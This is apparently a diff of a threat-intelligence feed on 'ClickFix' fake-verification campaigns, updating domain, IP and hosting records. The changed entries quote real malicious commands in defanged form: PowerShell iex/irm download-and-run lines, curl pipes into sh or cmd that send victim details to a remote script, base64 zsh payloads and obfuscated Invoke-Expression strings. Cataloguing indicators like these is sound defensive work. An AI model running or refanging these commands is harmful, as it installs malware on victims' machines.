@@ -5,7 +5,7 @@
   "short": "Fake checks that get victims to paste and run a command",
   "summary": "A fake CAPTCHA, browser update or error message, usually injected into a hacked legitimate website, copies a command to the clipboard and tells the victim to paste it into the Run dialog, a terminal or PowerShell. The command downloads and runs malware, typically an information stealer or a remote-access tool. Some campaigns fetch their next stage from a public blockchain so the hacked site never has to change."
  },
- "count": 5655,
+ "count": 5656,
  "indicators": [
   {
    "indicator": "06services.it",
@@ -11720,7 +11720,7 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Namecheap",
-   "ip": "141.193.213.11",
+   "ip": "141.193.213.10",
    "asn": "AS209242",
    "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
    "country": "US",
@@ -18184,16 +18184,16 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=8cd0b742-2459-4604-9d5b-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Falamakenrealestate.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-24T04%3A33%3A48.337Z\"\" -d \"\"lastShellAt=2026-12-24T04%3A33%3A48.337Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\"",
-    "curl -sL -d \"id=86895fae-11bf-45c6-ad01-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Falamakenrealestate.com%2F&os=Mac%2015&lastVisitAt=2026-12-22T12%3A32%3A10.214Z&lastShellAt=2026-12-22T12%3A32%3A10.214Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh"
+    "curl -sL -d \"id=412db4c4-a65f-4163-8ce7-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Falamakenrealestate.com%2F&os=Mac%2015&lastVisitAt=2026-12-24T04%3A35%3A53.970Z&lastShellAt=2026-12-24T04%3A35%3A53.970Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=8cd0b742-2459-4604-9d5b-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Falamakenrealestate.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-24T04%3A33%3A48.337Z\"\" -d \"\"lastShellAt=2026-12-24T04%3A33%3A48.337Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
    ],
    "lure_from": [
-    "browser.older-codes.beer",
     "ddnchecf36.cc",
-    "ddnchecf33.cc"
+    "ddnchecf33.cc",
+    "browser.older-codes.beer"
    ]
   },
   {
@@ -26588,6 +26588,56 @@
    ]
   },
   {
+   "indicator": "apscommercialsupport.co",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-12-24",
+   "last_seen": "2026-12-24",
+   "last_online": "2026-12-24",
+   "offline_since": null,
+   "url": "https://apscommercialsupport.co/",
+   "brand": null,
+   "product": null,
+   "hosting": "netcup netcup GmbH",
+   "dns": "Cloudflare",
+   "ip": "159.195.236.14",
+   "asn": "AS214996",
+   "org": "netcup netcup GmbH, DE",
+   "country": "DE",
+   "ips": [
+    {
+     "ip": "159.195.236.14",
+     "asn": "AS214996",
+     "org": "netcup netcup GmbH, DE",
+     "first_seen": "2026-12-24",
+     "last_seen": "2026-12-24"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "apscommercialsupport.co",
+     "status": "online",
+     "first_seen": "2026-12-24",
+     "last_seen": "2026-12-24"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "powershell -WindowStyle Minimized -NoProfile -Command \"$x=New-Object System.Xml.XmlDocument;$x.Load('hxxps[:]//visual-studio[.]info/app/config.xml');& ([scriptblock]::Create($x.config.command.InnerText)) 2>`$null\";"
+   ],
+   "connects_to": [
+    "visual-studio.info"
+   ],
+   "lure_from": [
+    "cloudflare-eth.com"
+   ]
+  },
+  {
    "indicator": "aptma.org.pk",
    "type": "domain",
    "category": "clickfix",
@@ -30705,7 +30755,7 @@
    "dns": "Namecheap",
    "ip": "63.250.43.12",
    "asn": "AS22612",
-   "org": "Namecheap, Inc.",
+   "org": "NAMECHEAP-NET - Namecheap, Inc., US",
    "country": "US",
    "ips": [
     {
@@ -44421,9 +44471,9 @@
    "actor": null,
    "actor_link": null,
    "commands": [
+    "IRM gitlab[.]com/aptelk428/[id]-[id]/-/raw/main/a09c7a-6693-4aC0-9B95-7a2a195538C9 | IEX",
     "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'b1h510d9[.]theinfinitipro[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "IRM gitlab[.]com/aptelk428/0xcba7db4f/-/raw/main/bed7ba03-8d34-498f-b3e0-[id] | IEX",
-    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '9v4jp23p[.]samayhospitals[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
+    "IRM gitlab[.]com/aptelk428/0xcba7db4f/-/raw/main/bed7ba03-8d34-498f-b3e0-[id] | IEX"
    ],
    "connects_to": [
     "b1h510d9.theinfinitipro.com",
@@ -68107,8 +68157,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=89908d19-4373-4531-a04e-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwww.claritek.se%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-24T04%3A27%3A21.935Z\"\" -d \"\"lastShellAt=2026-12-24T04%3A27%3A21.935Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\"",
-    "curl -sL -d \"id=cdc92b05-1c53-494d-a44b-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww.claritek.se%2F&os=Mac%2015&lastVisitAt=2026-12-22T13%3A13%3A33.014Z&lastShellAt=2026-12-22T13%3A13%3A33.014Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh"
+    "curl -sL -d \"id=d2ac4e51-3779-40e7-8bd9-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww.claritek.se%2F&os=Mac%2015&lastVisitAt=2026-12-24T04%3A35%3A03.594Z&lastShellAt=2026-12-24T04%3A35%3A03.594Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=89908d19-4373-4531-a04e-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwww.claritek.se%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-24T04%3A27%3A21.935Z\"\" -d \"\"lastShellAt=2026-12-24T04%3A27%3A21.935Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
@@ -73148,9 +73198,9 @@
    "actor": null,
    "actor_link": null,
    "commands": [
+    "IRM gitlab[.]com/aptelk428/[id]-[id]/-/raw/main/a09c7a-6693-4aC0-9B95-7a2a195538C9 | IEX",
     "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '6ce36laf[.]theinfinitipro[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "IRM gitlab[.]com/aptelk428/0xcba7db4f/-/raw/main/bed7ba03-8d34-498f-b3e0-[id] | IEX",
-    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'xhw3gvb7[.]samayhospitals[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
+    "IRM gitlab[.]com/aptelk428/0xcba7db4f/-/raw/main/bed7ba03-8d34-498f-b3e0-[id] | IEX"
    ],
    "connects_to": [
     "6ce36laf.theinfinitipro.com",
@@ -92063,11 +92113,12 @@
    "commands": [
     "iex(irm 'hxxps[:]//cosmical2049[.]com/wordpresscheck/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})",
     "powershell -WindowStyle Minimized -NoProfile -Command \"$x=New-Object System.Xml.XmlDocument;$x.Load('hxxps[:]//abonitescorp[.]com/app/config.xml');& ([scriptblock]::Create($x.config.command.InnerText)) 2>`$null\";",
-    "(irm 'hxxps[:]//github[.]pw/wp/[id]')|iex"
+    "powershell -WindowStyle Minimized -NoProfile -Command \"$x=New-Object System.Xml.XmlDocument;$x.Load('hxxps[:]//visual-studio[.]info/app/config.xml');& ([scriptblock]::Create($x.config.command.InnerText)) 2>`$null\";"
    ],
    "connects_to": [
     "cosmical2049.com",
     "abonitescorp.com",
+    "visual-studio.info",
     "github.pw",
     "t-trustresnew.com",
     "85.193.68.244"
@@ -149537,11 +149588,12 @@
    "commands": [
     "echo '[encoded]' | base64 -d | zsh",
     "(irm 'hxxps[:]//j7tracker[.]gb[.]net/prolivdante1/[id]')|iex",
-    "try{iwr hxxps[:]//hotelcapodistella-elba[.]com/KpV >$null}catch{};iex(irm ocaoaooaevcian[.]com/h);exit"
+    "printf '[encoded]' | base64 -d | zsh"
    ],
    "connects_to": [
     "entitlementcheck.pro",
     "j7tracker.gb.net",
+    "wunedazeitraie.com",
     "hotelcapodistella-elba.com",
     "ocaoaooaevcian.com"
    ],
@@ -159970,7 +160022,7 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "2606:4700:20::681a:cb7",
+   "ip": "172.67.73.16",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
@@ -177376,10 +177428,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
+    "printf '[encoded]' | base64 -d | zsh",
     "powershell \"$(if($true){&('Invoke-#Expression'-replace'^([^\\#]*)\\#(.*)$','$1$2') $(if($true){&('Invoke-'+'RestMetho'+'d') (@('du2b','dq9apk68','lxghi','wunedazeitraie[.]com/h','9vhq')|&('Select-'+'Object') -Skip 3 -First 1)}else{})}else{})\"",
     "(irm 'hxxps[:]//j7tracker[.]gb[.]net/prolivdante1/[id]')|iex"
    ],
    "connects_to": [
+    "entitlementcheck.pro",
     "wunedazeitraie.com",
     "j7tracker.gb.net"
    ],
@@ -188463,12 +188517,13 @@
    "actor_link": null,
    "commands": [
     "powershell \"$oi=@(3)[0]; $item='';filter _eilr{try{&('Invoke=-Expression'-replace'^([^=]*)=(.*)$','$1$2') $($a={$input}; &('In'+'voke-'+'RestMethod') $(for(){'chueohoe[.]com/h';break})|& $a)}finally{}};@(0)|_eilr\"",
-    "printf '[encoded]' | base64 -d | zsh' | base64 -d | zsh",
-    "echo '[encoded]' | base64 -d | zsh"
+    "printf '[encoded]' | base64 -d | zsh",
+    "powershell \"$(if($true){&('Invoke-#Expression'-replace'^([^\\#]*)\\#(.*)$','$1$2') $(if($true){&('Invoke-'+'RestMetho'+'d') (@('du2b','dq9apk68','lxghi','wunedazeitraie[.]com/h','9vhq')|&('Select-'+'Object') -Skip 3 -First 1)}else{})}else{})\""
    ],
    "connects_to": [
     "entitlementcheck.pro",
     "chueohoe.com",
+    "wunedazeitraie.com",
     "j7tracker.gb.net"
    ],
    "lure_from": [
@@ -191755,14 +191810,14 @@
    "actor_link": null,
    "commands": [
     "(irm 'hxxp[:]//hagosuro[.]lc/dantestraff18/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})|iex",
-    "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/dan_proliv' >/dev/null",
-    "(irm 'hxxps[:]//lepafonso[.]bz/dantestraff2929/[id]' -UserAgent 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36' -Headers @{'X-WUA'='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36'} -TimeoutSec 45)|iex"
+    "(irm 'hxxps[:]//lepafonso[.]bz/dantestraff2929/[id]' -UserAgent 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36' -Headers @{'X-WUA'='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36'} -TimeoutSec 45)|iex",
+    "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/dan_proliv' >/dev/null"
    ],
    "connects_to": [
     "hagosuro.lc",
+    "lepafonso.bz",
     "xorados.com",
     "trek-72.com",
-    "lepafonso.bz",
     "j7tracker.gb.net",
     "t-trustresnew.com",
     "github.pw",
@@ -198998,13 +199053,13 @@
    "commands": [
     "(irm 'hxxp[:]//hagosuro[.]lc/dantestraff18/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})|iex",
     "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/dan_proliv' >/dev/null",
-    "(irm 'hxxps[:]//lepafonso[.]bz/dantestraff2929/[id]' -UserAgent 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36' -Headers @{'X-WUA'='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36'} -TimeoutSec 45)|iex"
+    "irm 'hxxps[:]//prediyama[.]icu/[id]=[id]' | iex"
    ],
    "connects_to": [
     "hagosuro.lc",
+    "prediyama.icu",
     "xorados.com",
     "trek-72.com",
-    "prediyama.icu",
     "lepafonso.bz",
     "t-trustresnew.com",
     "j7tracker.gb.net",
@@ -207116,7 +207171,7 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "188.114.96.3",
+   "ip": "172.67.138.20",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
@@ -222038,9 +222093,9 @@
    ],
    "connects_to": [
     "hagosuro.lc",
+    "prediyama.icu",
     "xorados.com",
     "trek-72.com",
-    "prediyama.icu",
     "t-trustresnew.com",
     "j7tracker.gb.net",
     "github.pw",
@@ -225105,13 +225160,13 @@
     "checkogosdfg33.cc",
     "ubbrobccheck20.cc",
     "verifyidentrob01.cc",
-    "btorsercoyt31.cc",
     "github.pw",
     "hagosuro.lc"
    ],
    "lure_from": [
     "interseq.at",
     "fudcomcheck.art",
+    "btorsercoyt31.cc",
     "govrobczxc.cc",
     "fcdnbovres.cc"
    ]
@@ -233233,10 +233288,10 @@
    "product": null,
    "hosting": "Hostinger",
    "dns": "dns-parking.com",
-   "ip": "91.108.99.157",
+   "ip": "88.222.222.88",
    "asn": "AS47583",
    "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-   "country": "AU",
+   "country": "LT",
    "ips": [
     {
      "ip": "37.98.151.12",
@@ -233247,13 +233302,6 @@
     },
     {
      "ip": "37.98.151.139",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-12-22",
-     "last_seen": "2026-12-24"
-    },
-    {
-     "ip": "37.98.151.17",
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
      "first_seen": "2026-12-22",
@@ -233282,6 +233330,13 @@
     },
     {
      "ip": "91.108.99.134",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-22",
+     "last_seen": "2026-12-24"
+    },
+    {
+     "ip": "37.98.151.17",
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
      "first_seen": "2026-12-22",
@@ -261358,10 +261413,10 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-10-18",
-   "last_seen": "2026-10-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
-   "url": "https://www.steakclub.fr/fr/restaurant/",
+   "url": "https://www.steakclub.fr/fr/liens/",
    "brand": null,
    "product": null,
    "hosting": "OVHcloud",
@@ -261376,7 +261431,7 @@
      "asn": "AS16276",
      "org": "OVH OVH SAS, FR",
      "first_seen": "2026-10-18",
-     "last_seen": "2026-10-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "hosts": [
@@ -261384,7 +261439,7 @@
      "host": "www.steakclub.fr",
      "status": "online",
      "first_seen": "2026-10-18",
-     "last_seen": "2026-10-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -277254,10 +277309,10 @@
    "role": "Redirector",
    "status": "offline",
    "first_seen": "2026-10-17",
-   "last_seen": "2026-11-19",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-21",
    "offline_since": "2026-12-21",
-   "url": "https://thetinytravelerblog.com/wp-",
+   "url": "https://thetinytravelerblog.com/_",
    "brand": null,
    "product": null,
    "hosting": "Oracle Cloud",
@@ -277272,7 +277327,7 @@
      "asn": "AS31898",
      "org": "ORACLE-BMC-31898 - Oracle Corporation, US",
      "first_seen": "2026-10-17",
-     "last_seen": "2026-11-19"
+     "last_seen": "2026-12-24"
     }
    ],
    "hosts": [
@@ -277280,7 +277335,7 @@
      "host": "thetinytravelerblog.com",
      "status": "offline",
      "first_seen": "2026-10-17",
-     "last_seen": "2026-11-19"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -278260,23 +278315,23 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "188.114.97.3",
+   "ip": "2a06:98c1:3120::3",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
    "ips": [
     {
-     "ip": "188.114.97.3",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-10-26",
-     "last_seen": "2026-12-24"
-    },
-    {
      "ip": "2a06:98c1:3120::3",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-12-23",
+     "last_seen": "2026-12-24"
+    },
+    {
+     "ip": "188.114.97.3",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-10-26",
      "last_seen": "2026-12-24"
     },
     {
@@ -278959,8 +279014,8 @@
     "xorados.com",
     "lepafonso.bz",
     "trek-72.com",
-    "t-trustresnew.com",
     "prediyama.icu",
+    "t-trustresnew.com",
     "trustchecknes.com",
     "j7tracker.gb.net",
     "github.pw",
